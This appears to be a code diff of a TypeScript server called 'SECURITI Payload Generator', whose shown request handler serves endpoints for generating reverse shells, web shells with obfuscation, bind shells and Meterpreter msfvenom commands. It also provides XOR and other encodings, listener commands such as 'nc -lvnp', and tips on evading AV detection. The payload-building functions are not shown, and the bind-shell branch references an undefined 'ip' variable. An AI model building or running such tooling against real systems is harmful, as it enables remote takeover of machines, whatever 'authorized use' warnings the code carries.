+   676→          { status: 401 }
+   677→        );
+   678→      }
+   679→    }
+   680→    
+   681→    try {
+   682→      // Health check
+   683→      if (path === '/health' || path === '/') {
+   684→        return middleware.createResponse({
+   685→          status: 'ok',
+   686→          service: 'SECURITI Payload Generator (REAL)',
+   687→          version: '2.0.0-real',
+   688→          port: PORT,
+   689→          warning: '⚠️ This service generates REAL attack payloads. Authorized use only!',
+   690→          endpoints: {
+   691→            reverse_shell: 'POST /api/payload/reverse-shell',
+   692→            web_shell: 'POST /api/payload/web-shell',
+   693→            bind_shell: 'POST /api/payload/bind-shell',
+   694→            meterpreter: 'POST /api/payload/meterpreter',
+   695→            encode: 'POST /api/encode',
+   696→            listener: 'POST /api/listener/generate'
+   697→          }
+   698→        }, req);
+   699→      }
+   700→      
+   701→      // ==========================================
+   702→      // REVERSE SHELL GENERATION
+   703→      // ==========================================
+   704→      if (path === '/api/payload/reverse-shell' && req.method === 'POST') {
+   705→        const body: PayloadRequest = await req.json();
+   706→        const { type, ip, port, encode, xorKey, shell } = body;
+   707→        
+   708→        if (!type || !ip || !port) {
+   709→          return middleware.createResponse(
+   710→            { error: 'Missing required fields: type, ip, port' },
+   711→            req,
+   712→            { status: 400 }
+   713→          );
+   714→        }
+   715→        
+   716→        const payloads = generateReverseShell(type, ip, port, shell);
+   717→        
+   718→        // Apply encoding if requested
+   719→        let processedPayloads = payloads;
+   720→        if (encode) {
+   721→          processedPayloads = payloads.map(p => ({
+   722→            original: p,
+   723→            encoded: applyEncoding(p, encode, xorKey),
+   724→            encoding: encode
+   725→          }));
+   726→        }
+   727→        
+   728→        // Log operation
+   729→        operationLog.push({
+   730→          timestamp: new Date().toISOString(),
+   731→          operation: 'reverse_shell_generation',
+   732→          ip: req.headers.get('X-Forwarded-For') || 'unknown',
+   733→          payloadType: type,
+   734→          success: true
+   735→        });
+   736→        
+   737→        logger.audit('Reverse shell generated', {
+   738→          action: 'GENERATE_REVERSE_SHELL',
+   739→          resource: 'payload',
+   740→          ip: req.headers.get('X-Forwarded-For'),
+   741→          success: true,
+   742→          details: { type, targetIp: ip, targetPort: port, encoding: encode }
+   743→        });
+   744→        
+   745→        return middleware.createResponse({
+   746→          success: true,
+   747→          type,
+   748→          target: { ip, port },
+   749→          payloads: processedPayloads,
+   750→          count: payloads.length,
+   751→          warning: '⚠️ FOR AUTHORIZED SECURITY TESTING ONLY',
+   752→          usage: `Run listener first: nc -lvnp ${port}`
+   753→        }, req);
+   754→      }
+   755→      
+   756→      // ==========================================
+   757→      // WEB SHELL GENERATION
+   758→      // ==========================================
+   759→      if (path === '/api/payload/web-shell' && req.method === 'POST') {
+   760→        const body: WebShellRequest = await req.json();
+   761→        const { language, password, obfuscate } = body;
+   762→        
+   763→        if (!language) {
+   764→          return middleware.createResponse(
+   765→            { error: 'Missing required field: language' },
+   766→            req,
+   767→            { status: 400 }
+   768→          );
+   769→        }
+   770→        
+   771→        const shells = generateWebShell(language, password, obfuscate);
+   772→        
+   773→        // Log operation
+   774→        operationLog.push({
+   775→          timestamp: new Date().toISOString(),
+   776→          operation: 'web_shell_generation',
+   777→          ip: req.headers.get('X-Forwarded-For') || 'unknown',
+   778→          payloadType: language,
+   779→          success: true
+   780→        });
+   781→        
+   782→        logger.audit('Web shell generated', {
+   783→          action: 'GENERATE_WEB_SHELL',
+   784→          resource: 'webshell',
+   785→          ip: req.headers.get('X-Forwarded-For'),
+   786→          success: true,
+   787→          details: { language, hasPassword: !!password, obfuscated: obfuscate }
+   788→        });
+   789→        
+   790→        return middleware.createResponse({
+   791→          success: true,
+   792→          language,
+   793→          shells,
+   794→          count: shells.length,
+   795→          warning: '⚠️ FOR AUTHORIZED PENETRATION TESTING ONLY',
+   796→          detectionTips: [
+   797→            'Web shells are detected by AV/EDR via signature matching',
+   798→            'Obfuscation may bypass basic detection but not behavioral analysis',
+   799→            'Upload locations to check: /uploads/, /images/, /temp/, /cache/'
+   800→          ]
+   801→        }, req);
+   802→      }
+   803→      
+   804→      // ==========================================
+   805→      // BIND SHELL GENERATION
+   806→      // ==========================================
+   807→      if (path === '/api/payload/bind-shell' && req.method === 'POST') {
+   808→        const body: BindShellRequest = await req.json();
+   809→        const { type, port, encode, shell } = body;
+   810→        
+   811→        if (!type || !port) {
+   812→          return middleware.createResponse(
+   813→            { error: 'Missing required fields: type, port' },
+   814→            req,
+   815→            { status: 400 }
+   816→          );
+   817→        }
+   818→        
+   819→        const payloads = generateBindShell(type, port);
+   820→        
+   821→        // Apply encoding if requested
+   822→        let processedPayloads = payloads;
+   823→        if (encode) {
+   824→          processedPayloads = payloads.map(p => ({
+   825→            original: p,
+   826→            encoded: applyEncoding(p, encode),
+   827→            encoding: encode
+   828→          }));
+   829→        }
+   830→        
+   831→        logger.audit('Bind shell generated', {
+   832→          action: 'GENERATE_BIND_SHELL',
+   833→          resource: 'payload',
+   834→          ip: req.headers.get('X-Forwarded-For'),
+   835→          success: true,
+   836→          details: { type, port }
+   837→        });
+   838→        
+   839→        return middleware.createResponse({
+   840→          success: true,
+   841→          type,
+   842→          listenPort: port,
+   843→          payloads: processedPayloads,
+   844→          connectCommand: `nc ${ip || 'TARGET_IP'} ${port}`,
+   845→          warning: '⚠️ Bind shells listen on target - use with caution!'
+   846→        }, req);
+   847→      }
+   848→      
+   849→      // ==========================================
+   850→      // METERPRETER PAYLOAD GENERATION
+   851→      // ==========================================
+   852→      if (path === '/api/payload/meterpreter' && req.method === 'POST') {
+   853→        const body = await req.json();
+   854→        const { platform, lhost, lport } = body;
+   855→        
+   856→        if (!platform || !lhost || !lport) {
+   857→          return middleware.createResponse(
+   858→            { error: 'Missing required fields: platform, lhost, lport' },
+   859→            req,
+   860→            { status: 400 }
+   861→          );
+   862→        }
+   863→        
+   864→        const payloads = generateMeterpreterPayload(platform, lhost, lport);
+   865→        
+   866→        logger.audit('Meterpreter payload generated', {
+   867→          action: 'GENERATE_METERPRETER',
+   868→          resource: 'payload',
+   869→          ip: req.headers.get('X-Forwarded-For'),
+   870→          success: true,
+   871→          details: { platform, lhost, lport }
+   872→        });
+   873→        
+   874→        return middleware.createResponse({
+   875→          success: true,
+   876→          platform,
+   877→          lhost,
+   878→          lport,
+   879→          commands: payloads,
+   880→          note: 'These are msfvenom commands - requires Metasploit Framework installed',
+   881→          setupGuide: {
+   882→            step1: 'Start MSF handler: msfconsole',
+   883→            step2: `Use exploit/multi/handler, set PAYLOAD appropriate to ${platform}`,
+   884→            step3: `Set LHOST=${lhost}, LPORT=${lport}`,
+   885→            step4: 'Run exploit, then execute generated payload on target'
+   886→          }
+   887→        }, req);
+   888→      }
+   889→      
+   890→      // ==========================================
+   891→      // ENCODING ENDPOINT
+   892→      // ==========================================
+   893→      if (path === '/api/encode' && req.method === 'POST') {
+   894→        const body = await req.json();
+   895→        const { payload, encoding, xorKey } = body;
+   896→        
+   897→        if (!payload || !encoding) {
+   898→          return middleware.createResponse(
+   899→            { error: 'Missing required fields: payload, encoding' },
+   900→            req,
+   901→            { status: 400 }
+   902→          );
+   903→        }
+   904→        
+   905→        let result: any = { original: payload, encoding };
+   906→        
+   907→        try {
+   908→          switch (encoding.toLowerCase()) {
+   909→            case 'base64':
+   910→              result.encoded = base64Encode(payload);
+   911→              result.decodeCommand = `echo '${result.encoded}' | base64 -d`;
+   912→              break;
+   913→            case 'hex':
+   914→              result.encoded = hexEncode(payload);
+   915→              result.decodeCommand = `echo '${result.encoded}' | xxd -r -p`;
+   916→              break;
+   917→            case 'url':
+   918→            case 'urlencode':
+   919→              result.encoded = urlEncode(payload);
+   920→              result.decodeCommand = `python3 -c "import urllib.parse; print(urllib.parse.unquote('${result.encoded}'))"`;
+   921→              break;
+   922→            case 'double-url':
+   923→              result.encoded = doubleUrlEncode(payload);
+   924→              break;
+   925→            case 'xor':
+   926→              if (!xorKey) throw new Error('XOR encoding requires xorKey');
+   927→              const xorResult = xorEncode(payload, xorKey);
+   928→              result.encoded = xorResult.encoded;
+   929→              result.decoder = xorResult.decoder;
+   930→              break;
+   931→            default:
+   932→              throw new Error(`Unsupported encoding: ${encoding}`);
+   933→          }
+   934→          
+   935→          result.success = true;
+   936→        } catch (error: any) {
+   937→          result.success = false;
+   938→          result.error = error.message;
+   939→        }
+   940→        
+   941→        logger.info('Encoding applied', { encoding, payloadLength: payload.length });
+   942→        
+   943→        return middleware.createResponse(result, req);
+   944→      }
+   945→      
+   946→      // ==========================================
+   947→      // LISTENER COMMAND GENERATION
+   948→      // ==========================================
+   949→      if (path === '/api/listener/generate' && req.method === 'POST') {
+   950→        const body: ListenerRequest = await req.json();
+   951→        const { type, ip, port, ssl } = body;
+   952→        
+   953→        if (!type || !port) {
+   954→          return middleware.createResponse(
+   955→            { error: 'Missing required fields: type, port' },
+   956→            req,
+   957→            { status: 400 }
+   958→          );
+   959→        }
+   960→        
+   961→        const command = generateListenerCommand(type, ip || '0.0.0.0', port, ssl);
+   962→        
+   963→        return middleware.createResponse({
+   964→          success: true,
+   965→          listenerType: type,
+   966→          command,
+   967→          alternatives: Object.keys({
+   968→            nc: true, ncat: true, socat: true, metasploit: true
+   969→          }).filter(k => k !== type)
+   970→        }, req);
+   971→      }
+   972→      
+   973→      // ==========================================
+   974→      // GET AVAILABLE PAYLOAD TYPES
+   975→      // ==========================================
+   976→      if (path === '/api/types' && req.method === 'GET') {
+   977→        return middleware.createResponse({
+   978→          reverseShells: ['bash', 'python', 'perl', 'php', 'nc', 'powershell', 'ruby', 'nodejs', 'java', 'awk', 'socat'],
+   979→          webShells: ['php', 'asp', 'aspx', 'jsp', 'python'],
+   980→          bindShells: ['nc', 'python', 'php', 'perl', 'ruby', 'socat'],
+   981→          encodings: ['base64', 'hex', 'url', 'double-url', 'xor'],
+   982→          meterpreterPlatforms: ['windows', 'linux', 'python', 'php', 'android', 'osx']
+   983→        }, req);
+   984→      }
+   985→      
+   986→      // ==========================================
+   987→      // AUDIT LOG ENDPOINT
+   988→      // ==========================================
+   989→      if (path === '/api/audit/log' && req.method === 'GET') {
+   990→        return middleware.createResponse({
+   991→          totalOperations: operationLog.length,
+   992→          operations: operationLog.slice(-100), // Last 100 operations
+   993→          warning: 'Audit log for compliance and forensics'
+   994→        }, req);
+   995→      }
+   996→      
+   997→      // 404 Handler
+   998→      return middleware.createResponse({
+   999→        error: 'Not Found',
+  1000→        availableEndpoints: [
+  1001→          'GET /health',
+  1002→          'GET /api/types',
+  1003→          'POST /api/payload/reverse-shell',
+  1004→          'POST /api/payload/web-shell',
+  1005→          'POST /api/payload/bind-shell',
+  1006→          'POST /api/payload/meterpreter',
+  1007→          'POST /api/encode',
+  1008→          'POST /api/listener/generate',
+  1009→          'GET /api/audit/log'
+  1010→        ]
+  1011→      }, req, { status: 404 });
+  1012→      
+  1013→    } catch (error: any) {
+  1014→      logger.error('Request processing failed', error, { path });
+  1015→      return middleware.createResponse(
+  1016→        { error: error.message || 'Internal server error' },
+  1017→        req,
+  1018→        { status: 500 }
+  1019→      );
+  1020→    }
+  1021→  }
+  1022→});
+  1023→
+  1024→// ============================================================================
+  1025→// STARTUP
+  1026→// ============================================================================
+  1027→
+  1028→console.log(`
+  1029→╔═══════════════════════════════════════════════════════════════╗
+  1030→║                                                               ║
+  1031→║   🎯 SECURITI PAYLOAD GENERATOR (REAL)                       ║
+  1032→║   ─────────────────────────────                               ║
+  1033→║   Actual Attack Payload Generation                            ║
+  1034→║                                                               ║
+  1035→║   ⚠️  WARNING: Generates REAL working attack payloads!   ⚠️  ║
+  1036→║   For AUTHORIZED security testing only!                       ║
+  1037→║                                                               ║
+  1038→║   Features:                                                   ║
+  1039→║   • Real Reverse Shells (11 types)                            ║
+  1040→║   • Real Web Shells (5 languages)                             ║
+  1041→║   • Bind Shells (6 variants)                                  ║
+  1042→║   • Meterpreter Templates                                     ║
+  1043→║   • Real Encoding (Base64, Hex, XOR, etc.)                    ║
+  1044→║   • Authentication Required                                   ║
+  1045→║   • Full Audit Logging                                        ║
+  1046→║                                                               ║
+  1047→║   Port: ${PORT}                                                  ║
+  1048→║   Status: Running ✅                                          ║
+  1049→║                                                               ║
+  1050→╚═══════════════════════════════════════════════════════════════╝
+  1051→`);
+  1052→
+  1053→logger.info('Payload Generator service started', { port: PORT, mode: 'REAL' });
+  1054→
+  1055→export { server };
+  1056→
